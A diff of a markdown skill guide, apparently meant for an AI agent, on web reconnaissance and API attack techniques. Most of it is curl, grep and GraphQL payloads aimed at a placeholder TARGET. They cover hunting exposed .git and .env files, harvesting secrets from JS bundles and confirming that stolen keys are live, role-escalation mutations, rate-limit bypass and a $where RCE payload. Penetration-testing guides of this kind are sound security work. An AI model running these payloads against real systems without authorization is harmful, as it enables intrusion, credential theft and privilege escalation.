@@ -18,6 +18,7 @@ This skill consolidates proven discovery techniques from the AnarCry scanner kno
 CSP headers document the application's API surface by listing allowed domains in `connect-src`, `script-src`, and other directives. This is passive recon that generates zero WAF alerts.
 
 **Extraction:**
+
 ```bash
 # Extract CSP from headers
 curl -sI 'https://TARGET/' | grep -i content-security-policy
@@ -33,6 +34,7 @@ curl -s 'https://TARGET/' | grep -i 'content-security-policy'
 ```
 
 **What to look for:**
+
 - Internal APIs: domains containing `internal`, `staging`, `admin`, `dev`, `api-internal`
 - Backend endpoints in `connect-src` - these are the actual API servers
 - Third-party services that may be accessible without auth
@@ -51,7 +53,8 @@ curl -s 'https://TARGET/' | grep -i 'content-security-policy'
 An exposed API spec is a complete map of every endpoint, parameter, schema, and auth requirement - no fuzzing needed.
 
 **Discovery paths (test all):**
-```
+
+```text
 /swagger.json               /openapi.json
 /v2/api-docs                /v3/api-docs
 /swagger-ui.html            /swagger-ui/index.html
@@ -63,6 +66,7 @@ An exposed API spec is a complete map of every endpoint, parameter, schema, and 
 ```
 
 **Bypass techniques:**
+
 ```bash
 # Direct access
 curl -s https://TARGET/swagger.json | python3 -m json.tool
@@ -76,6 +80,7 @@ curl -s https://TARGET/api/v2/swagger.json
 ```
 
 **What to extract from spec:**
+
 - Admin/internal/debug endpoints not linked in the UI
 - Endpoints accepting DELETE/PUT without documented auth
 - Data models revealing internal schemas (user roles, permissions, PII fields)
@@ -94,7 +99,8 @@ curl -s https://TARGET/api/v2/swagger.json
 Probe for files and endpoints that should never be publicly accessible: source control, environment files, backups, debug panels.
 
 **Critical paths to test:**
-```
+
+```text
 # Source control
 /.git/config    /.git/HEAD    /.git/logs/HEAD    /.svn/entries
 
@@ -116,6 +122,7 @@ Probe for files and endpoints that should never be publicly accessible: source c
 ```
 
 **Git repository reconstruction:**
+
 ```bash
 # Check if .git is exposed
 curl -s -o /dev/null -w "%{http_code}" https://TARGET/.git/config
@@ -129,6 +136,7 @@ gitleaks detect --source output-dir/
 ```
 
 **Path variation techniques:**
+
 - With/without trailing slash
 - Case variations: `/Admin`, `/ADMIN`, `/aDmin`
 - Extension variants: `.bak`, `.old`, `.swp`, `.orig`, `~`
@@ -147,6 +155,7 @@ gitleaks detect --source output-dir/
 Secrets hardcoded in JS bundles, source maps, HTML, or config endpoints are directly exploitable.
 
 **Secret patterns to grep:**
+
 ```bash
 # AWS Access Key
 grep -oP 'AKIA[0-9A-Z]{16}' bundle.js
@@ -171,6 +180,7 @@ grep -iE '(secret|password|api_key|token|private_key)\s*[:=]\s*["'"'"'][^"'"'"']
 ```
 
 **Source map discovery:**
+
 ```bash
 # Find source map references
 curl -s https://TARGET/static/js/main.js | grep -oP 'sourceMappingURL=\K[^\s]+'
@@ -180,12 +190,14 @@ curl -s https://TARGET/static/js/main.js.map | grep -oP 'api[_-]?key["\s:=]+[A-Z
 ```
 
 **JS chunk discovery (Next.js, Webpack):**
+
 ```bash
 curl -s https://TARGET | grep -oP '/_next/static/chunks/[a-zA-Z0-9._-]+\.js'
 curl -s https://TARGET | grep -oP '/static/js/[a-zA-Z0-9._-]+\.js'
 ```
 
 **Validation commands (confirm keys are live):**
+
 ```bash
 # AWS
 aws sts get-caller-identity --access-key-id AKIA... --secret-access-key ...
@@ -215,6 +227,7 @@ curl -s "https://slack.com/api/auth.test?token=xoxb-..."
 Error pages in production expose stack traces, file paths, framework versions, database info, and sometimes credentials.
 
 **Trigger techniques:**
+
 ```bash
 # Malformed JSON
 curl -s -D - https://TARGET/api -X POST \
@@ -240,6 +253,7 @@ curl -s -D - "https://TARGET/?x=$(python3 -c 'print("A"*2000)')"
 ```
 
 **What to extract:**
+
 - Stack traces: class names, method names, line numbers, dependency versions
 - File system paths: `/home/deploy/app/src/...` reveals OS, deploy user, app structure
 - Server/framework versions: `Server: Apache/2.4.49`, `X-Powered-By: Express/4.17.1`
@@ -247,6 +261,7 @@ curl -s -D - "https://TARGET/?x=$(python3 -c 'print("A"*2000)')"
 - Environment variables: `DATABASE_URL`, `AWS_SECRET_ACCESS_KEY`, `JWT_SECRET`
 
 **Escalation chains:**
+
 - Error disclosure + LFI: revealed paths make path traversal precise instead of brute-force
 - Error disclosure + SQLi: DB error messages convert blind SQLi to error-based with direct exfiltration
 - Error disclosure + RCE: exact framework versions enable targeted exploit selection
@@ -263,6 +278,7 @@ curl -s -D - "https://TARGET/?x=$(python3 -c 'print("A"*2000)')"
 Modern frameworks embed configuration in global JavaScript variables that are readable by anyone.
 
 **Extraction:**
+
 ```bash
 # Next.js __NEXT_DATA__
 curl -s https://TARGET | grep -oP '(?<=<script id="__NEXT_DATA__" type="application/json">)[^<]+'
@@ -284,6 +300,7 @@ curl -s https://TARGET/_nuxt/entry.js | grep -oiE '(apiBase|baseURL|API_URL|BACK
 ```
 
 **Browser console (when interactive):**
+
 ```javascript
 JSON.stringify(window.__NEXT_DATA__?.runtimeConfig, null, 2)
 JSON.stringify(window.__NUXT__?.config?.public, null, 2)
@@ -292,7 +309,8 @@ window.env || window._env_ || window.__ENV__ || window.APP_CONFIG
 ```
 
 **Keys that should never be in public config:**
-```
+
+```text
 API_KEY / SECRET_KEY / DATABASE_URL / MONGO_URI / REDIS_URL
 AWS_ACCESS_KEY_ID / AWS_SECRET_ACCESS_KEY
 STRIPE_SECRET_KEY / GITHUB_TOKEN / JWT_SECRET
@@ -312,6 +330,7 @@ SMTP_PASSWORD / SESSION_SECRET / SENTRY_DSN
 GraphQL's single endpoint concentrates the entire attack surface. Introspection reveals everything; even without it, field suggestions leak schema incrementally.
 
 **Endpoint discovery:**
+
 ```bash
 # Test common paths
 for path in /graphql /api/graphql /v1/graphql /gql /query /graphiql /playground; do
@@ -322,6 +341,7 @@ done
 ```
 
 **Introspection:**
+
 ```bash
 # Full schema dump
 curl -s https://TARGET/graphql -H 'Content-Type: application/json' \
@@ -341,6 +361,7 @@ curl -s https://TARGET/graphql -H 'Content-Type: application/json' \
 ```
 
 **IDOR and authorization testing:**
+
 ```graphql
 # Direct user access
 { user(id: "123") { id email role passwordHash } }
@@ -353,6 +374,7 @@ mutation { updateUser(id: "OTHER_USER_ID", input: { role: "ADMIN" }) { id role }
 ```
 
 **Batching for brute force / rate limit bypass:**
+
 ```graphql
 # Alias enumeration (single request, many operations)
 {
@@ -372,6 +394,7 @@ mutation {
 ```
 
 **Advanced attacks:**
+
 ```graphql
 # Filter injection ($where/sift - RCE vector)
 { tasks(filter: "{\"$where\": \"process.mainModule.require('child_process').execSync('id')\"}") { id } }
@@ -389,6 +412,7 @@ mutation {
 ## Methodology Summary
 
 **Passive phase (zero alerts):**
+
 1. Extract CSP headers - map backend APIs and third-party services
 2. Check `__NEXT_DATA__`, `__NUXT__`, `window.env` - extract runtime config
 3. Download and search JS bundles for hardcoded secrets
